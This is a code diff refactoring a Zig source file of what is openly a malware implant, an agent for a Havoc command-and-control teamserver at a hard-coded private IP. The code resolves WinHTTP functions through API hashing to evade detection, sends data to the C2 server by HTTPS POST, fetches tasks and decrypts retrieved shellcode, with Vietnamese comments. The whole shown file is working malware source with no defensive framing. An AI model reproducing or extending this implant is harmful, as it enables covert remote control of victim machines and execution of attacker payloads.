@@ -1,26 +1,10 @@
 const std = @import("std");
-const root = @import("../root.zig");
-const common = root.common;
-const api = root.api;
-const tasking = root.core.tasking;
-const storage = root.storage;
+const common = @import("../common.zig");
+const resolver = @import("../api/resolver.zig");
+const defs = @import("../definitions/definitions.zig");
+const tasking = @import("../core/tasking.zig");
+const storage = @import("../storage/crypto.zig");
 const dbg = common.dbg;
-
-// ===================================================================
-// WinHttp Definitions & Prototypes
-// ===================================================================
-const HINTERNET = ?*anyopaque;
-const WINHTTP_ACCESS_TYPE_DEFAULT_PROXY = 0;
-const WINHTTP_FLAG_SECURE = 0x00800000;
-
-const WINHTTP_OPEN = *const fn (?[*:0]const u16, u32, ?[*:0]const u16, ?[*:0]const u16, u32) callconv(common.WINAPI) HINTERNET;
-const WINHTTP_CONNECT = *const fn (HINTERNET, [*:0]const u16, u16, u32) callconv(common.WINAPI) HINTERNET;
-const WINHTTP_OPEN_REQUEST = *const fn (HINTERNET, ?[*:0]const u16, ?[*:0]const u16, ?[*:0]const u16, ?[*:0]const u16, ?[*]?[*:0]const u16, u32) callconv(common.WINAPI) HINTERNET;
-const WINHTTP_SEND_REQUEST = *const fn (HINTERNET, ?[*:0]const u16, u32, ?*const anyopaque, u32, u32, usize) callconv(common.WINAPI) i32;
-const WINHTTP_RECEIVE_RESPONSE = *const fn (HINTERNET, ?*anyopaque) callconv(common.WINAPI) i32;
-const WINHTTP_QUERY_DATA_AVAILABLE = *const fn (HINTERNET, ?*u32) callconv(common.WINAPI) i32;
-const WINHTTP_READ_DATA = *const fn (HINTERNET, *anyopaque, u32, *u32) callconv(common.WINAPI) i32;
-const WINHTTP_CLOSE_HANDLE = *const fn (HINTERNET) callconv(common.WINAPI) i32;
 
 // C2 Configuration (Havoc Teamserver in WSL)
 const C2_HOST = std.unicode.utf8ToUtf16LeStringLiteral("172.29.49.190");
@@ -34,25 +18,25 @@ const USER_AGENT = u16_ua: {
 pub fn sendHavocRequest(allocator: std.mem.Allocator, packet: []const u8) !?[]u8 {
     dbg("Sending Havoc request ({d} bytes)...", .{packet.len});
 
-    // 1. Resolve APIs (Reuse logic from FetchTask but for POST)
-    const pOpen: WINHTTP_OPEN = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPOPEN) orelse return null);
-    const pConnect: WINHTTP_CONNECT = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPCONNECT) orelse return null);
-    const pOpenReq: WINHTTP_OPEN_REQUEST = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPOPENREQUEST) orelse return null);
-    const pSendReq: WINHTTP_SEND_REQUEST = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPSENDREQUEST) orelse return null);
-    const pRecvRes: WINHTTP_RECEIVE_RESPONSE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPRECEIVERESPONSE) orelse return null);
-    const pQueryData: WINHTTP_QUERY_DATA_AVAILABLE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPQUERYDATAAVAILABLE) orelse return null);
-    const pReadData: WINHTTP_READ_DATA = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPREADDATA) orelse return null);
-    const pClose: WINHTTP_CLOSE_HANDLE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPCLOSEHANDLE) orelse return null);
+    // 1. Resolve APIs
+    const pOpen: defs.WINHTTP.WIN_HTTP_OPEN = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPOPEN) orelse return null);
+    const pConnect: defs.WINHTTP.WIN_HTTP_CONNECT = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPCONNECT) orelse return null);
+    const pOpenReq: defs.WINHTTP.WIN_HTTP_OPEN_REQUEST = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPOPENREQUEST) orelse return null);
+    const pSendReq: defs.WINHTTP.WIN_HTTP_SEND_REQUEST = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPSENDREQUEST) orelse return null);
+    const pRecvRes: defs.WINHTTP.WIN_HTTP_RECEIVE_RESPONSE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPRECEIVERESPONSE) orelse return null);
+    const pQueryData: defs.WINHTTP.WIN_HTTP_QUERY_DATA_AVAILABLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPQUERYDATAAVAILABLE) orelse return null);
+    const pReadData: defs.WINHTTP.WIN_HTTP_READ_DATA = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPREADDATA) orelse return null);
+    const pClose: defs.WINHTTP.WIN_HTTP_CLOSE_HANDLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPCLOSEHANDLE) orelse return null);
 
-    const hSession = pOpen(USER_AGENT, WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, null, null, 0) orelse return null;
+    const hSession = pOpen(@ptrCast(USER_AGENT), defs.WINHTTP.WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, null, null, 0) orelse return null;
     defer _ = pClose(hSession);
 
-    const hConnect = pConnect(hSession, C2_HOST, C2_PORT, 0) orelse return null;
+    const hConnect = pConnect(hSession, @ptrCast(C2_HOST), C2_PORT, 0) orelse return null;
     defer _ = pClose(hConnect);
 
     // Havoc yêu cầu POST cho mọi giao tiếp
     const method = std.unicode.utf8ToUtf16LeStringLiteral("POST");
-    const hRequest = pOpenReq(hConnect, method, C2_PATH, null, null, null, WINHTTP_FLAG_SECURE) orelse return null;
+    const hRequest = pOpenReq(hConnect, @ptrCast(method), @ptrCast(C2_PATH), null, null, null, defs.WINHTTP.WINHTTP_FLAG_SECURE) orelse return null;
     defer _ = pClose(hRequest);
 
     // Gửi dữ liệu binary
@@ -85,25 +69,25 @@ pub fn FetchTask(allocator: std.mem.Allocator) !?tasking.TaskPacket {
     dbg("Initiating WinHttp connection to C2...", .{});
 
     // 1. Resolve APIs
-    const pOpen: WINHTTP_OPEN = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPOPEN) orelse return null);
-    const pConnect: WINHTTP_CONNECT = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPCONNECT) orelse return null);
-    const pOpenReq: WINHTTP_OPEN_REQUEST = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPOPENREQUEST) orelse return null);
-    const pSendReq: WINHTTP_SEND_REQUEST = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPSENDREQUEST) orelse return null);
-    const pRecvRes: WINHTTP_RECEIVE_RESPONSE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPRECEIVERESPONSE) orelse return null);
-    const pQueryData: WINHTTP_QUERY_DATA_AVAILABLE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPQUERYDATAAVAILABLE) orelse return null);
-    const pReadData: WINHTTP_READ_DATA = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPREADDATA) orelse return null);
-    const pClose: WINHTTP_CLOSE_HANDLE = @ptrCast(api.resolver.resolveAPI(api.resolver.H_WINHTTP, api.resolver.H_WINHTTPCLOSEHANDLE) orelse return null);
+    const pOpen: defs.WINHTTP.WIN_HTTP_OPEN = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPOPEN) orelse return null);
+    const pConnect: defs.WINHTTP.WIN_HTTP_CONNECT = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPCONNECT) orelse return null);
+    const pOpenReq: defs.WINHTTP.WIN_HTTP_OPEN_REQUEST = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPOPENREQUEST) orelse return null);
+    const pSendReq: defs.WINHTTP.WIN_HTTP_SEND_REQUEST = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPSENDREQUEST) orelse return null);
+    const pRecvRes: defs.WINHTTP.WIN_HTTP_RECEIVE_RESPONSE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPRECEIVERESPONSE) orelse return null);
+    const pQueryData: defs.WINHTTP.WIN_HTTP_QUERY_DATA_AVAILABLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPQUERYDATAAVAILABLE) orelse return null);
+    const pReadData: defs.WINHTTP.WIN_HTTP_READ_DATA = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPREADDATA) orelse return null);
+    const pClose: defs.WINHTTP.WIN_HTTP_CLOSE_HANDLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_WINHTTP, defs.HASHES.H_WINHTTPCLOSEHANDLE) orelse return null);
 
     // 2. Open Session
-    const hSession = pOpen(USER_AGENT, WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, null, null, 0) orelse return null;
+    const hSession = pOpen(@ptrCast(USER_AGENT), defs.WINHTTP.WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, null, null, 0) orelse return null;
     defer _ = pClose(hSession);
 
     // 3. Connect to Host
-    const hConnect = pConnect(hSession, C2_HOST, C2_PORT, 0) orelse return null;
+    const hConnect = pConnect(hSession, @ptrCast(C2_HOST), C2_PORT, 0) orelse return null;
     defer _ = pClose(hConnect);
 
     // 4. Open Request (HTTPS)
-    const hRequest = pOpenReq(hConnect, null, C2_PATH, null, null, null, WINHTTP_FLAG_SECURE) orelse return null;
+    const hRequest = pOpenReq(hConnect, null, @ptrCast(C2_PATH), null, null, null, defs.WINHTTP.WINHTTP_FLAG_SECURE) orelse return null;
     defer _ = pClose(hRequest);
 
     // 5. Send Request
@@ -136,7 +120,6 @@ pub fn FetchTask(allocator: std.mem.Allocator) !?tasking.TaskPacket {
     dbg("Successfully fetched {d} bytes from C2.", .{response_data.items.len});
 
     // 8. Tách Header Task ID và Giải mã Payload (Giả lập logic tasking)
-    // Cấu trúc gói tin: [1 byte TaskID][N bytes Obfuscated Data]
     const full_data = try response_data.toOwnedSlice(allocator);
     const task_id_byte = full_data[0];
     const task_id = @as(tasking.TaskId, @enumFromInt(task_id_byte));
@@ -146,7 +129,7 @@ pub fn FetchTask(allocator: std.mem.Allocator) !?tasking.TaskPacket {
     const shellcode_len = encrypted_payload.len / 9; // Giả sử dùng Jigsaw
     const clean_shellcode = try allocator.alloc(u8, shellcode_len);
 
-    try storage.crypto.processPayload(allocator, encrypted_payload, clean_shellcode);
+    try storage.processPayload(allocator, encrypted_payload, clean_shellcode);
     
     // Cleanup full_data sau khi đã có shellcode sạch
     allocator.free(full_data);
